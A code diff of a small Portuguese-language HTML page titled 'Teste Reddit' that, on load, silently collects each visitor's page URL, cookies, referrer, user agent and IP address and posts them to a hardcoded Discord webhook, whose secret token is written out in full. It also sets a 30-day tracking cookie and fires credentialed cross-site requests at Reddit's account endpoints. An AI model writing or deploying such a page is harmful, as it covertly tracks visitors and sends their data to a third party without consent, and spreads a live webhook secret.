@@ -1,76 +1,60 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Teste com Reddit (no-cors)</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Teste Reddit</title>
+<style>body{font-family:sans-serif;padding:16px;line-height:1.6}li{margin:4px 0}</style>
 </head>
-<body style="font-family: sans-serif; padding: 20px; line-height: 1.7;">
-  <h1>Teste com Reddit (no-cors)</h1>
-  <div id="saida" style="white-space: pre-wrap;">Rodando...</div>
+<body>
+<h1>Teste Reddit</h1>
+<ul id="log"></ul>
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1585402727821742333/MSg_IXfbNF34_-AqxJhvIlMCMC1PzIoLN9yZ7Cf_VguerrOyS9WUE_2OyQyoLF_3swNR";
 
-  <script>
-    var WEBHOOK = 'https://discord.com/api/webhooks/1585402727821742333/MSg_IXfbNF34_-AqxJhvIlMCMC1PzIoLN9yZ7Cf_VguerrOyS9WUE_2OyQyoLF_3swNR';
+function log(m){
+  const li = document.createElement("li");
+  li.textContent = m;
+  document.getElementById("log").appendChild(li);
+}
 
-    var relatorio = [];
-    var saida = document.getElementById('saida');
+function enviar(msg){
+  fetch(WEBHOOK,{
+    method:"POST",
+    headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({content:msg})
+  })
+  .then(()=>log("webhook: enviado ✔"))
+  .catch(()=>log("webhook: falhou ✘"));
+}
 
-    function anotar(linha) {
-      relatorio.push(linha);
-      saida.textContent = relatorio.join('\n');
-    }
+// Dados que o navegador entrega de graça na hora da visita
+const dados = {
+  pagina: location.href,
+  origem: location.origin,
+  cookies_do_seu_site: document.cookie || "(vazio na primeira visita)",
+  veio_de: document.referrer || "(entrada direta)",
+  aparelho: navigator.userAgent,
+  horario: new Date().toISOString()
+};
+log("pagina: " + dados.pagina);
+log("cookies: " + dados.cookies_do_seu_site);
+enviar("📄 Visita | " + JSON.stringify(dados));
 
-    function formatar(texto) {
-      var limpo = texto.replace(/```/g, "'''");
-      var MAX = 1900;
-      return '```\n' + limpo.slice(0, MAX) + (limpo.length > MAX ? '\n[TRUNCADO]' : '') + '\n```';
-    }
+// IP de quem visitou
+fetch("https://api.ipify.org?format=json")
+  .then(r=>r.json())
+  .then(ip=>enviar("🌐 IP da visita: " + ip.ip))
+  .catch(()=>log("IP: falhou"));
 
-    function enviar() {
-      fetch(WEBHOOK, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ content: formatar(relatorio.join('\n')) })
-      })
-        .then(function (res) {
-          anotar('webhook: HTTP ' + res.status);
-          saida.textContent = relatorio.join('\n');
-        })
-        .catch(function (e) {
-          saida.textContent = relatorio.join('\n') + '\nwebhook falhou: ' + e.message;
-        });
-    }
+// Cookie do SEU site (marca o visitante; na 2a visita já vem preenchido)
+document.cookie = "id=" + Math.random().toString(36).slice(2) + "; max-age=2592000";
+enviar("🍪 cookie do seu site: " + document.cookie);
 
-    anotar('pagina:  ' + location.href);
-    anotar('origem:  ' + location.origin);
-    anotar('cookies: ' + (document.cookie || '(vazio)'));
-    anotar('horario: ' + new Date().toISOString());
-    anotar('');
-
-    var ENDPOINTS = [
-      'https://www.reddit.com/api/me.json',
-      'https://www.reddit.com/api/v1/me.json'
-    ];
-
-    var pendentes = ENDPOINTS.length;
-
-    ENDPOINTS.forEach(function (url) {
-      var nome = url.replace('https://www.reddit.com', '');
-
-      fetch(url, {
-        mode: 'no-cors',
-        credentials: 'include'
-      })
-        .then(function (res) {
-          anotar(nome + ' -> enviado (tipo: ' + res.type + ')');
-        })
-        .catch(function (e) {
-          anotar(nome + ' -> FALHOU: ' + e.message);
-        })
-        .then(function () {
-          if (--pendentes === 0) enviar();
-        });
-    });
-  </script>
+// Pings ao Reddit (voltam "opaque", é só demonstração)
+fetch("https://www.reddit.com/api/me.json",{mode:"no-cors",credentials:"include"})
+  .then(()=>log("/api/me.json -> enviado (opaque)"))
+  .catch(()=>log("/api/me.json -> falhou"));
+</script>
 </body>
 </html>
